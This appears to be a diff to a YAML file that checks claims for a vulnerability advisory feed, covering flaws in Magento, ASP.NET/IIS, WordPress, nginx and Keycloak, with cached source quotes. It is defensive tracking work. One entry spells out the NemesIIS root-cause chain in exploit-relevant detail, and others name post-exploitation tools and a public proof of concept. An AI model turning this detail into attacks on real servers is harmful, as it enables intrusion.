+      - "https://helpx.adobe.com/security/products/magento/apsb26-146.html :: …y code execution. Adobe is aware of CVE-2026-75650 being exploited in the wild. ### Affected Versions **Product** **Version** **Platform** 2.4.8-2026-aug and earlier 2.4.7-2026-aug and earlier 2.4.6-2026-aug and earlier 2.4.5-2026-aug and earlier 2.4.4-2026-aug and earlier 1.5.2-2026-aug and earlier 1.4.2-2026-aug and earlier 1.3.4-2026-aug and earlier 1.3.3…"
+      - "https://sansec.io/research/stylesmuggler-0day :: …against the `2026-aug` releases of Adobe Commerce 2.4.4 to 2.4.9, Magento Open Source 2.4.4 to 2.4.9, and Adobe Commerce B2B 1.3.3 to 1.5.3. Older versions in those branches are affected too, but the patch is unverified there. Adobe publishes nothing for the 2.2 and 2.3 branches or for 2.4.0 to 2.4.3, which are out of support. Scandiweb has [backported the…"
+  - claim_id: "dd06a1a20c"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "section 2026-12-20T15:35:30Z"
+    kind: cited
+    text: "Sansec's page, last updated 2026-09-14, adds attempts that poison `var/log/system.log` and `var/log/exception.log` and a store compromised on September 9 with the gs-netcat relay, the WraithC2 remote-access tool and an edit to Magento's `vendor/magento/framework/App/View.php` that loads remote code, so it no longer supports the statement that the backdoor was not used beyond installation and beaconing ("
+    urls: ["https://sansec.io/research/stylesmuggler-0day"]
+    tags: [date]
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: ….9 is affected. **Developing investigation.**Sansec is publishing early because stores are being compromised right now. The threat actors are quickly iterating so we update this article with new indicators as we learn more. **Last updated:**September 14, 2026, 17:00 UTC. StyleSmuggler injects malicious code into Magento's template system. By using the `style…"
+  - claim_id: "1f06f7ab60"
+    entry: 2026-09-08/stylesmuggler-cve-2026-75650-magento-adobe-commerce-rce
+    surface: "record 2026-12-20T15:35:30Z"
+    kind: record-summary
+    text: "Adobe's bulletin lists Magento Open Source 2.4.6 to 2.4.9, not 2.4.4 to 2.4.9, which is Sansec's range; Sansec's revised page adds log-file poisoning variants and a later post-exploitation chain, so the compromise check now covers Magento's View.php and the log files, and the statement that no use beyond beaconing was seen is withdrawn; the pre-hotfix advice to disable GraphQL, no longer on Sansec's page, leaves the immediate action; the analysis is cut back within its bound."
+    tags: [version, exploitation, revision]
+    fetch: cache
+    passages:
+      - "https://sansec.io/research/stylesmuggler-0day :: …seen so far. However, we recommend to install the Adobe patch anyway. The attack surface behind this bug is large, and the operators have changed their payloads several times a day since September 4. ## Affected versions Sansec reproduced the full unauthenticated chain on clean **Magento Open Source 2.4.7, 2.4.8 and 2.4.9**. The first victim ran 2.4.6-p15 wi…"
+      - "https://helpx.adobe.com/security/products/magento/apsb26-146.html :: …arlier 2.4.4-2026-aug and earlier 1.5.2-2026-aug and earlier 1.4.2-2026-aug and earlier 1.3.4-2026-aug and earlier 1.3.3-2026-aug and earlier 2.4.8-2026-aug and earlier 2.4.7-2026-aug and earlier 2.4.6-2026-aug and earlier ### Solution Adobe categorizes these updates with the following [priority ratings](https://www.adobe.com/trust/security/bulletins-and-adv…"
+  - claim_id: "7808913be2"
+    entry: 2026-12-10/cve-2026-142748-nemesiis-microsoft-net-framework-asp-net
+    surface: "section 2026-12-16T04:48:28Z"
+    kind: uncited
+    text: "Trend Micro's notice of 2026-12-15, which it revised on 2026-12-17 to address registrants of its corporate partner portal, says that attacks exploiting NemesIIS led one of its IIS servers to leak partner-portal data (names, company names, e-mail addresses, user names and portal passwords) although it had identified more than 50,000 potentially affected assets, started defensive measures at once and contained earlier attempts."
+    tags: [date, exploitation, revision]
+    fetch: cache
+    passages:
+      - "https://status.etherscan.io/incidents/q6ybsk24b2rw :: …ed support. In light of the recently disclosed NemesIIS vulnerability (CVE-2026-142748) and IIS2Bleed (CVE-2026-145705) affecting Microsoft ASP.NET and IIS, we conducted a review of our infrastructure and identified instances of exploitation on some of our servers. Our team has initiated remediation measures, including applying relevant security patches, rot…"
+      - "https://watchtowr.com/intelligence/nemesiis-microsoft-iis-remote-code-execution-cve-2026-142748/ :: date_published: \"2026-12-08\" # JSON-LD datePublished date_modified: \"2026-12-17\" # JSON-LD dateModified ## Key Facts - **Industry name:** NemesIIS - **CVE:** [CVE-2026-142748](https://nvd.nist.gov/vuln/detail/CVE-2026-142748) - **CVSS:** 9.8 Critical (CVSS 3.1) - **Exploited in the wild:** Yes, reported by [CISA KEV](https://www.cisa.gov/known-exploited-vuln…"
+  - claim_id: "302487edb0"
+    entry: 2026-12-10/cve-2026-142748-nemesiis-microsoft-net-framework-asp-net
+    surface: "section 2026-12-20T15:28:34Z"
+    kind: cited
+    text: "The ASP.NET filter that strips the cookieless-session token from the URL does not reset its saved query position when it removes a parent-directory segment, so query text leaks into the path; the .NET Framework's legacy path normaliser collapses segments of three or more dots, and the suspicious-path check falls back to a simplified test when the physical path exceeds 259 characters or holds a colon after the drive letter, which lets the request reach an old administration page in the Windows component store; and the VB.NET code generator writes the page's file path into a line pragma, where Unicode look-alike quotation marks and the Unicode line separator break out of the string and become compiled code ("
+    urls: ["https://asec.ahnlab.com/en/97175/"]
+    tags: [count]
+    fetch: cache
+    passages:
+      - "https://asec.ahnlab.com/en/97175/ :: …k on every request; however, this check has the following vulnerability: * If the physical path exceeds 259 characters or contains a colon (:) in a location other than immediately after a drive letter, the system falls back to a simplified check for long paths instead of the standard check that compares the normalized results. * The simplified check only loo…"
+  - claim_id: "b4423c8394"
+    entry: 2026-12-10/cve-2026-142748-nemesiis-microsoft-net-framework-asp-net
+    surface: "section 2026-12-20T15:28:34Z"
+    kind: cited
+    text: "It saw attempts to steal ASP.NET machine keys from Exchange servers where the only process that alerted was the Visual Basic .NET compiler under the Exchange Web Services application pool, and notes that a compiler launch alone does not confirm that a key was taken; it also saw in-memory execution attempts through Cloudflare Quick Tunnels and a deployment it may link to Pikabot ("
+    urls: ["https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet"]
+    tags: [scope, modality]
+    fetch: cache
+    passages:
+      - "https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet :: …nels and a malware deployment that may be linked to Pikabot. Over the weekend, much of our response work focused on Exchange servers. In the Exchange incidents involving attempts to steal ASP.NET machine keys, the only process activity that alerted was `vbc.exe`, the Visual Basic .NET compiler, running under the Exchange Web Services (EWS) application pool.…"
+    mentions:  # absence claim: every mention of its terms on the cached body
+      - "https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet :: Quick ×2: «…robing. In separate incidents, we've seen attempts to run code in memory using Cloudflare Quick Tunnels and a malware deployment that may be linked to Pikabot. Over the weekend, much of…» | «…follow-on activity specific to Exchange. ### In-memory execution attempts via Cloudflare Quick Tunnels On a small number of systems, we observed IIS worker processes launch PowerShell…»"
+      - "https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet :: Tunnels ×4: «…. In separate incidents, we've seen attempts to run code in memory using Cloudflare Quick Tunnels and a malware deployment that may be linked to Pikabot. Over the weekend, much of our res…» | «…w-on activity specific to Exchange. ### In-memory execution attempts via Cloudflare Quick Tunnels On a small number of systems, we observed IIS worker processes launch PowerShell in attem…» | «…a downloader that repeatedly tried to fetch more malware. - **Delivery through Cloudflare tunnels.** On at least two servers, attackers used Cloudflare tunnels to deliver an unsigned bina…» | «…Delivery through Cloudflare tunnels.** On at least two servers, attackers used Cloudflare tunnels to deliver an unsigned binary disguised as a Windows security service. - **Opportunistic…»"
+      - "https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet :: Pikabot ×5: «…e in memory using Cloudflare Quick Tunnels and a malware deployment that may be linked to Pikabot. Over the weekend, much of our response work focused on Exchange servers. In the Exchange…» | «…. However, the available telemetry did not establish what code, if any, ran. ### Possible Pikabot deployment on one host In one incident, the post-exploitation process telemetry showed ac…» (+3 more: grep the page for them)"
+      - "https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet :: Cloudflare ×8: «…e general probing. In separate incidents, we've seen attempts to run code in memory using Cloudflare Quick Tunnels and a malware deployment that may be linked to Pikabot. Over the weekend, m…» | «…monitor for follow-on activity specific to Exchange. ### In-memory execution attempts via Cloudflare Quick Tunnels On a small number of systems, we observed IIS worker processes launch Power…» (+6 more: grep the page for them)"
+  - claim_id: "d0194cae36"
+    entry: 2026-12-10/cve-2026-142748-nemesiis-microsoft-net-framework-asp-net
+    surface: "section 2026-12-20T15:28:34Z"
+    kind: cited
+    text: "Etherscan's update of 2026-12-16 says an unauthorised party accessed some of its web servers between 9 and 11 December, that it has found no sign of further activity since 14 December and the servers are secured, and that its review of the files involved continues ("
+    urls: ["https://status.etherscan.io/incidents/q6ybsk24b2rw"]
+    tags: [date]
+    fetch: cache
+    passages:
+      - "https://status.etherscan.io/incidents/q6ybsk24b2rw :: …December 2026. What happened Our investigation found that an unauthorized party gained access to some of our web servers between 9 and 11 December 2026. As of 14 December, we have found no further sign of ongoing activity, and the affected servers have been secured. Our review of the files involved is continuing, and we will share any further findings. What…"
+  - claim_id: "bdba0ccc92"
+    entry: 2026-12-10/cve-2026-142748-nemesiis-microsoft-net-framework-asp-net
+    surface: "section 2026-12-20T15:28:34Z"
+    kind: cited
+    text: "Siemens's SSA-774070 also lists SiPass and Siveillance Video, all versions, as affected by CVE-2026-142748 and CVE-2026-145705 ("
+    urls: ["https://cert-portal.siemens.com/productcert/html/ssa-774070.html"]
+    tags: [scope]
+    fetch: fresh
+    passages:
+      - "https://cert-portal.siemens.com/productcert/html/ssa-774070.html :: …dows security updates via Windows Update. See further recommendations from section Mitigations | | Siveillance Video All versions affected by all CVEs CVE-2026-142748 CVE-2026-145705 | Install the latest Windows and .NET security updates via Windows Update. See further recommendations from section Mitigations | ## Remediations by CVE (from Siemens ProductCER…"
+  - claim_id: "53bd834ef7"
+    entry: 2026-12-10/cve-2026-142748-nemesiis-microsoft-net-framework-asp-net
+    surface: "section 2026-12-20T15:28:34Z"
+    kind: uncited
+    text: "AhnLab ASEC describes the root cause as three flaws reached with one unauthenticated request."
+    tags: [count]
+    fetch: cache
+    passages:
+      - "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-142748 :: …k allows an unauthorized attacker to execute code over a network. How could an attacker exploit this vulnerability? An unauthenticated attacker could send a specially crafted request to an affected ASP.NET application running on .NET Framework that allows runtime compilation. Successful exploitation could allow the attacker to execute code with the permissio…"
+      - "https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet :: …Payload requests arrived over both HTTPS and plain HTTP, so exposure is not limited to port 443. ## **Proof of Concept** A proof of concept for CVE-2026-142748 is already public. [<u>VulnCheck's root-cause analysis</u>](https://www.vulncheck.com/blog/cve-2026-142748-nemesiis) includes a basic proof of concept, and Searchlight's write-up describes the exploi…"
+  - claim_id: "83f0f36f14"
+    entry: 2026-12-10/cve-2026-142748-nemesiis-microsoft-net-framework-asp-net
+    surface: "section 2026-12-20T15:28:34Z"
+    kind: uncited
+    text: "ASEC says legacy path handling applies when `httpRuntime targetFramework` in web.config is 4.6.2 or lower or not set, so a default site with no web.config is affected too."
+    tags: [version]
+    fetch: cache
+    passages:
+      - "https://asec.ahnlab.com/en/97175/ :: …gComparison.Ordinal); if (i >= 0 && (path.Length == i + 3 || path[i + 3] == '\\\\')) return true; … } ``` Legacy path handling is enabled when the `httpRuntime targetFramework` in `web.config` is less than or equal to 4.6.2 or is not specified. Therefore, the default site—which lacks a `web.config` file—is also affected. An attack request places a colon at the…"
+      - "https://www.bitdefender.com/en-us/blog/businessinsights/technical-advisory-nemesiis-rce-in-iis-and-aspnet-framework-cve-2026-142748 :: …r than 4.6.2, or not declared at all. The declaration is the httpRuntime targetFramework setting in the site’s web.config, the per-site configuration file that tells .NET which version’s behavior the application expects. The default configuration has legacy handling on, and in its experience most applications either leave the target undeclared or set it belo…"
+  - claim_id: "c7e4910ce6"
+    entry: 2026-12-10/cve-2026-142748-nemesiis-microsoft-net-framework-asp-net
+    surface: "section 2026-12-20T15:28:34Z"
+    kind: uncited
+    text: "Huntress counted at least 3,722 impacted servers in about 3,354 organisations under 1,712 partners as of 19:21 UTC on 2026-12-15."
+    tags: [date, count]
+    fetch: cache
+    passages:
+      - "https://www.cisa.gov/sites/default/files/feeds/known_exploited_vulnerabilities.json :: …-345\", \"CWE-502\" ] }, { \"cveID\": \"CVE-2026-123903\", \"vendorProject\": \"Broadcom\", \"product\": \"VMware vCenter Server\", \"vulnerabilityName\": \"Broadcom VMware vCenter Server Improper Authentication Vulnerability\", \"dateAdded\": \"2026-12-15\", \"shortDescription\": \"Broadcom VMware vCenter Server contains an improper authentication vulnerability in VMware Directory S…"
+      - "https://www.vulncheck.com/blog/cve-2026-142748-nemesiis :: …smx` services. The most likely pages to be targeted successfully with exploits for CVE-2026-105519 are probably `.axd` pages, at least under default IIS configs. # Exposure There is no way to count vulnerable servers from the scan data, because patch level isn't visible remotely. VulnCheck [Target Intelligence](https://www.vulncheck.com/product/target-intell…"
+  - claim_id: "bf38ce31a5"
+    entry: 2026-12-10/cve-2026-142748-nemesiis-microsoft-net-framework-asp-net
+    surface: "record 2026-12-20T15:28:34Z"
+    kind: record-summary
+    text: "AhnLab ASEC published the flaw's root cause; Huntress's count rose to at least 3,722 servers by 2026-12-15 with machine-key theft attempts on Exchange; Etherscan dated the access to 9 to 11 December; Siemens's list adds SiPass and Siveillance Video; Trend Micro's notice now names partner-portal registrants."
+    tags: [date, count]
+    fetch: cache
+    passages:
+      - "https://www.vulncheck.com/blog/cve-2026-142748-nemesiis :: …smx` services. The most likely pages to be targeted successfully with exploits for CVE-2026-105519 are probably `.axd` pages, at least under default IIS configs. # Exposure There is no way to count vulnerable servers from the scan data, because patch level isn't visible remotely. VulnCheck [Target Intelligence](https://www.vulncheck.com/product/target-intell…"
+      - "https://www.cisa.gov/news-events/alerts/2026/12/09/cisa-adds-six-known-exploited-vulnerabilities-catalog :: …ables and sidebars the extract may drop), page order: a source's date is the one its title or document table names - \"2026-12-09: Release Date › December 09, 2026 › CISA has added six new vulnerabilities to its\" # CISA Adds Six Known Exploited Vulnerabilities to Catalog CISA has added six new vulnerabilities to its [Known Exploited Vulnerabilities (KEV) Cata…"
+  - claim_id: "e3e7031436"
+    entry: 2026-09-24/wordpress-cve-2026-87902-page-template-traversal-rce
+    surface: "sourcing_note"
+    kind: frontmatter
+    text: "CVSS 4.0 9.2 is the score in WordPress's own GHSA advisory and leads the title; Wordfence rates the flaw CVSS 3.1 8.1 (High). Patchstack confirmed active file-write exploitation on 2026-09-23."
+    tags: [date, cvss, exploitation, fix]
+    fetch: cache
+    passages:
+      - "https://ressl.ch/blog/cve-2026-87902-wordpress/ :: …late resolution include a readable local PHP file outside the active theme directories. Under specific theme and server conditions, that inclusion can be turned into remote code execution. The official WordPress advisory assigns 9.2/10 under CVSS 4.0 and lists WordPress 7.1.2 as the fixed release for the 7.1 branch, alongside backports to older branches down…"
+      - "https://www.wordfence.com/blog/2026/09/psa-critical-unauthenticated-path-traversal-vulnerability-patched-in-wordpress-core/ :: …WordPress/wordpress-develop/security/advisories/GHSA-7hp8-65ch-5whp) and has a CVSS v4.0 score of **9.2 (Critical)**. The vulnerability can allow an unauthenticated attacker to make WordPress include a readable PHP file from outside the active theme directory. If the site’s active theme and server environment meet the necessary conditions, the included file…"
+  - claim_id: "8f6a0aeaeb"
+    entry: 2026-09-24/wordpress-cve-2026-87902-page-template-traversal-rce
+    surface: "body"
+    kind: cited
+    text: ") — with no authenticated administrative action involved ("
+    urls: ["https://ressl.ch/blog/cve-2026-87902-wordpress/"]
+    fetch: cache
+    passages:
+      - "https://ressl.ch/blog/cve-2026-87902-wordpress/ :: …ublic query variables arrive together. WordPress accepts pagename and pageid from an anonymous form POST. No authenticated administrative action is involved. 2. Early sanitization preserves encoded characters. A double-encoded traversal reaches query processing with percent-encoded octets still present. The encoded separators are not treated as ordinary path…"
+  - claim_id: "4956289ab4"
+    entry: 2026-09-24/wordpress-cve-2026-87902-page-template-traversal-rce
+    surface: "body"
+    kind: cited
+    text: "), which Ressl says can be turned into remote code execution ("
+    urls: ["https://ressl.ch/blog/cve-2026-87902-wordpress/"]
+    fetch: cache
+    passages:
+      - "https://ressl.ch/blog/cve-2026-87902-wordpress/ :: …late resolution include a readable local PHP file outside the active theme directories. Under specific theme and server conditions, that inclusion can be turned into remote code execution. The official WordPress advisory assigns 9.2/10 under CVSS 4.0 and lists WordPress 7.1.2 as the fixed release for the 7.1 branch, alongside backports to older branches down…"
+  - claim_id: "356151b12c"
+    entry: 2026-09-24/wordpress-cve-2026-87902-page-template-traversal-rce
+    surface: "section 2026-12-20T15:36:31Z"
+    kind: cited
+    text: "Robert Ressl's write-up says no authenticated administrative action is involved and that the file inclusion can be turned into remote code execution; the finer details previously attributed to it are not on that page ("
+    urls: ["https://ressl.ch/blog/cve-2026-87902-wordpress/"]
+    tags: [attribution]
+    fetch: cache
+    passages:
+      - "https://ressl.ch/blog/cve-2026-87902-wordpress/ :: …discovered and reported privately through HackerOne. CVE-2026-87902 allows an unauthenticated attacker to make page-template resolution include a readable local PHP file outside the active theme directories. Under specific theme and server conditions, that inclusion can be turned into remote code execution. The official WordPress advisory assigns 9.2/10 unde…"
+  - claim_id: "b7584363ee"
+    entry: 2026-09-24/wordpress-cve-2026-87902-page-template-traversal-rce
+    surface: "section 2026-12-20T15:36:31Z"
+    kind: cited
+    text: "Wordfence rates the flaw CVSS 3.1 8.1 (High), beside the CVSS 4.0 9.2 in WordPress's own advisory ("
+    urls: ["https://www.wordfence.com/blog/2026/09/psa-critical-unauthenticated-path-traversal-vulnerability-patched-in-wordpress-core/"]
+    tags: [cvss]
+    fetch: cache
+    passages:
+      - "https://www.wordfence.com/blog/2026/09/psa-critical-unauthenticated-path-traversal-vulnerability-patched-in-wordpress-core/ :: …WordPress/wordpress-develop/security/advisories/GHSA-7hp8-65ch-5whp) and has a CVSS v4.0 score of **9.2 (Critical)**. The vulnerability can allow an unauthenticated attacker to make WordPress include a readable PHP file from outside the active theme directory. If the site’s active theme and server environment meet the necessary conditions, the included file…"
+  - claim_id: "eb0c4f77be"
+    entry: 2026-09-24/wordpress-cve-2026-87902-page-template-traversal-rce
+    surface: "record 2026-12-20T15:36:31Z"
+    kind: record-summary
+    text: "The no-account, lab-image and privilege details were cited to a blog page that does not carry them, so the analysis keeps what that page says; the sourcing note's NVD figures rested on no cited page and are replaced by Wordfence's rating."
+    fetch: cache
+    passages:
+      - "https://www.wordfence.com/blog/2026/09/psa-critical-unauthenticated-path-traversal-vulnerability-patched-in-wordpress-core/ :: …backported the fix. * * * ## What Makes This Vulnerability Serious What makes this vulnerability serious is that it affects WordPress Core rather than a single optional plugin or theme. An attacker does not need to authenticate, convince an administrator to click a link, or find a separate privilege-escalation vulnerability before reaching the vulnerable pa…"
+  - claim_id: "25b0bb1dab"
+    entry: 2026-11-19/nginx-nginx2root-five-unauth-memory-corruption-flaws
+    surface: "summary"
+    kind: frontmatter
+    text: "F5 and the nginx project fixed five memory-corruption flaws in the nginx data plane on 2026-11-18, two in HTTP/2 and one each in HTTP/3, the resolver and the mail proxy, which CERT-EU says can lead to unauthenticated code execution as the worker process. The latest fixed builds are nginx 1.31.11 and 1.30.9 and NGINX Plus 37.3.2.1 and 37.0.10.1, and NGINX Plus R33 to R36 have no update. Rapid7 published a proof of concept for CVE-2026-123007, which Singapore's CSA says is reportedly exploited while CERT-EU reports no exploitation. Palo Alto Networks, Veeam, Cisco, Siemens and Synology list affected appliances."
+    tags: [date, version, count, modality, exploitation, fix]
+    fetch: cache
+    passages:
+      - "https://cert.europa.eu/publications/security-advisories/2026-022/ :: …lished an advisory addressing five vulnerabilities in NGINX that allow an unauthenticated remote attacker to execute code with the privileges of the NGINX worker process \\[1, 2\\]. While researchers managed to successfully demonstrate the use of CVE-2026-123007 \\[1\\], no exploitation in the wild has been reported yet. It is recommended to swiftly update NGINX…"
+      - "https://security-hub.ncsc.admin.ch/#/posts/13203 :: …chnical Analysis: https://www.wiz.io/blog/nginx-http2-rce-vulnerabilities - Technical Analysis: https://www.rapid7.com/blog/post/ve-cve-2026-123007-critical-nginx-http-2-integer-underflow-leads-to-rce-fixed - Technical Analysis: https://xint.io/blog/nginx2root-remote-code-execution - Proof of Concept: https://github.com/sfewer-r7/CVE-2026-123007 (public PoC…"
+  - claim_id: "9298d44e78"
+    entry: 2026-11-19/nginx-nginx2root-five-unauth-memory-corruption-flaws
+    surface: "actions[2]"
+    kind: frontmatter
+    text: "Update Synology DSM 7.4 to 7.4.1-90080-2 or above, DSM 7.3 to 7.3.2-86009-6, DSM 7.2.2 to 7.2.2-72806-11, DSM 7.2.1 to 7.2.1-69057-14, DSM 7.1 to 7.1.1-42962-10, DSM 6.2 to 6.2.4-25556-9, BeeStation OS 1.5 to 1.5.6-68000, APM 2.0, 1.2, 1.1 and 1.0 to 2.0.2-88107 and DSM Enterprise 1.0 to 1.0.1-101205-1 or 1.0.1-101795-1 or above (Synology recommends 7.3.2-86009-6 or above on DSM 7.2.x), because Synology rates every listed product Critical and CVE-2026-123007 lets remote attackers read or write arbitrary files."
+    tags: [version, scope]
+    fetch: cache
+    passages:
+      - "https://www.synology.com/en-global/support/security/Synology_SA_26_20 :: …ove. | | APM 1.1 | Critical | Upgrade to 2.0.2-88107 or above. | | APM 1.0 | Critical | Upgrade to 2.0.2-88107 or above. | | BeeStation OS 1.5 | Critical | Upgrade to 1.5.6-68000 or above. | | DSM 7.4 | Critical | Upgrade to 7.4.1-90080-2 or above. | | DSM 7.3 | Critical | Upgrade to 7.3.2-86009-6 or above. | | DSM 7.2.2 | Critical | Upgrade to 7.2.2-72806-1…"
+      - "https://www.wiz.io/blog/nginx-http2-rce-vulnerabilities :: …s both vulnerabilities as soon as it is available. Product CVE and first affected version or branch Fixed releases NGINX OSS CVE-2026-123633: 1.19.7 1.30.7 stable; 1.31.9 mainline NGINX Plus CVE-2026-123633: R33; 37.0.0 37.0.7.1; 37.2.0.1 NGINX OSS CVE-2026-123007: 1.9.5 1.30.7 stable; 1.31.9 mainline NGINX Plus CVE-2026-123007: R33; 37.0.0 37.0.8.1; 37.3.0.…"
+  - claim_id: "148d87a838"
+    entry: 2026-11-19/nginx-nginx2root-five-unauth-memory-corruption-flaws
+    surface: "section 2026-12-13T15:29:53Z"
+    kind: cited
+    text: "Synology revised SA-26:20 on 2026-12-09 to list DSM 6.2 as fixed in 6.2.4-25556-9 and on 2026-12-11 to list DSM Enterprise 1.0 as fixed in 1.0.1-101205-1 or 1.0.1-101795-1 or above ("
+    urls: ["https://www.synology.com/en-global/support/security/Synology_SA_26_20"]
+    tags: [date, version, revision, fix]
+    fetch: fresh
+    passages:
+      - "https://www.synology.com/en-global/support/security/Synology_SA_26_20 :: …ve. | | DSM 6.2 | Critical | Upgrade to 6.2.4-25556-9 or above. | | DSM Enterprise 1.0 | Critical | Upgrade to 1.0.1-101205-1 or 1.0.1-101795-1 or above. | | SRM 1.3 | Not affected | N/A | | SRM 1.2 | Not affected | N/A | **Mitigation** Disable HTTP/2 under Control Panel > Network > Connectivity. **Detail** - CVE-2026-123007 - Severity: Important - CVSS3 Bas…"
+  - claim_id: "d7f5da9dad"
+    entry: 2026-11-19/nginx-nginx2root-five-unauth-memory-corruption-flaws
+    surface: "section 2026-12-20T15:44:06Z"
+    kind: cited
+    text: "Synology's SA-26:20 has listed DSM Enterprise 1.0 as fixed in 1.0.1-101205-1 or 1.0.1-101795-1 or above since its revision of 2026-12-11, two days before the previous update described that fix as still ongoing, so the product needs the update rather than HTTP/2 turned off ("
+    urls: ["https://www.synology.com/en-global/support/security/Synology_SA_26_20"]
+    tags: [date, version, count, revision, fix]
+    fetch: fresh
+    passages:
+      - "https://www.synology.com/en-global/support/security/Synology_SA_26_20 :: …ve. | | DSM 6.2 | Critical | Upgrade to 6.2.4-25556-9 or above. | | DSM Enterprise 1.0 | Critical | Upgrade to 1.0.1-101205-1 or 1.0.1-101795-1 or above. | | SRM 1.3 | Not affected | N/A | | SRM 1.2 | Not affected | N/A | **Mitigation** Disable HTTP/2 under Control Panel > Network > Connectivity. **Detail** - CVE-2026-123007 - Severity: Important - CVSS3 Bas…"
+  - claim_id: "7c30a4e59d"
+    entry: 2026-11-19/nginx-nginx2root-five-unauth-memory-corruption-flaws
+    surface: "record 2026-12-20T15:44:06Z"
+    kind: record-summary
+    text: "Synology's SA-26:20 has listed fixed DSM Enterprise 1.0 builds since its revision of 2026-12-11, which the 2026-12-13 update described as still pending; the action now names those builds instead of turning HTTP/2 off."
+    tags: [date, revision, fix]
+    fetch: cache
+    passages:
+      - "https://www.synology.com/en-global/support/security/Synology_SA_26_20 :: …ate is the one its title or document table names - \"2026-11-19: Publish Time: › 2026-11-19 15:47:17 › UTC+8\" - \"2026-12-11: Last Updated: › 2026-12-11 10:49:01 › UTC+8\" - \"2026-11-20: 2 › 2026-11-20 › Update fix status for DSM 7.3 and DSM 7.4.\" - \"2026-11-24: 3 › 2026-11-24 › Update fix status for APM 1.2, APM 2.0, DSM 7.1, DSM 7.2.1, \" # Synology-SA-26:20 N…"
+      - "https://cert-portal.siemens.com/productcert/html/ssa-935812.html :: …ate is the one its title or document table names - \"2026-11-20: Publication Date: › 2026-11-20 › Last Update:\" | Publication Date: | | | Last Update: | | | Current Version: | V1.0 | | CVSS v3.1 Base Score: | 8.1 | | CVSS v4.0 Base Score: | 9.2 | | Affected Product and Versions | Remediation | |---|---| | All versions | Currently no fix is available | | All v…"
+  - claim_id: "6bef880803"
+    entry: 2026-12-19/cve-2026-127227-red-hat-keycloak-external-identity-brokering
+    surface: "cves[CVE-2026-114461]"
+    kind: frontmatter
+    text: "{\"id\": \"CVE-2026-114461\", \"cvss\": \"8.1\", \"status\": [\"patch-available\"], \"affected\": \"Keycloak builds without the 26.8.3 fix (the release notes state no range)\", \"fixed\": \"Keycloak 26.8.3 (2026-12-15)\", \"auth\": \"post-auth\", \"vector\": \"zero-click\"}"
+    tags: [date, version, cvss, fix]
+    fetch: cache
+    passages:
+      - "https://access.redhat.com/security/cve/CVE-2026-114461 :: # CVE-2026-114461 (Red Hat) Public date: 2026-12-15T14:30:00Z Red Hat severity: Important · CVSS 3 8.1 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:N) · CWE-287 ## Description A flaw was found in the WebAuthn Passwordless Authenticator component of Keycloak, which provides secure, password-free login capabilities. The issue occurs when the system fails to ver…"
+      - "https://censys.com/advisory/cve-2026-127227/ :: …ort. The upstream fix for this CVE also closes CVE-2026-114461, a WebAuthn passwordless authentication bypass. Keycloak 26.8.3 carries about 40 security fixes in total. The Keycloak project names 26.8.2 as affected, but Red Hat also fixed the flaw in products built on Keycloak 18 and 26.4, so earlier upstream releases are not safe to assume unaffected. *Host…"
+  - claim_id: "57c6f1a021"
+    entry: 2026-12-19/cve-2026-127227-red-hat-keycloak-external-identity-brokering
+    surface: "section 2026-12-20T15:50:14Z"
+    kind: cited
+    text: "Red Hat rates CVE-2026-114461 Important with CVSS 3.1 8.1, exploitable over the network with low privileges and no user interaction ("
+    urls: ["https://access.redhat.com/security/cve/CVE-2026-114461"]
+    tags: [cvss, exploitation]
+    fetch: fresh
+    passages:
+      - "https://access.redhat.com/security/cve/CVE-2026-114461 :: # CVE-2026-114461 (Red Hat) Public date: 2026-12-15T14:30:00Z Red Hat severity: Important · CVSS 3 8.1 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:N) · CWE-287 ## Description A flaw was found in the WebAuthn Passwordless Authenticator component of Keycloak, which provides secure, password-free login capabilities. The issue occurs when the system fails to ver…"
+  - claim_id: "2cb919d214"
+    entry: 2026-12-19/cve-2026-127227-red-hat-keycloak-external-identity-brokering
+    surface: "record 2026-12-20T15:50:14Z"
+    kind: record-summary
+    text: "Red Hat's page for CVE-2026-114461 gives its CVSS 3.1 score of 8.1 and the low privileges it requires."
+    tags: [cvss]
+    fetch: cache
+    passages:
+      - "https://access.redhat.com/security/cve/CVE-2026-114461 :: # CVE-2026-114461 (Red Hat) Public date: 2026-12-15T14:30:00Z Red Hat severity: Important · CVSS 3 8.1 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:N) · CWE-287 ## Description A flaw was found in the WebAuthn Passwordless Authenticator component of Keycloak, which provides secure, password-free login capabilities. The issue occurs when the system fails to ver…"
+      - "https://access.redhat.com/security/cve/CVE-2026-127227 :: # CVE-2026-127227 (Red Hat): keycloak: Account takeover via reusable post-broker login completion state in identity brokering Public date: 2026-12-15T14:30:00Z Red Hat severity: Critical · CVSS 3 9.6 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:N) · CWE-841 Bugzilla: https://bugzilla.redhat.com/show_bug.cgi?id=2572646 ## Description A flaw was found in Keyclo…"
+pages:  # walk page by page: one call per page greps the passages of all its claims (several pages in one message). body: the fire's cached text, other: the raw page or another reader's copy (a date, sidebar or version table the extract dropped is only there), fetch: fresh = read it again with --fresh, cache = read the body, dates: what the cached page states about itself (a clause reporting a revised figure names the update)
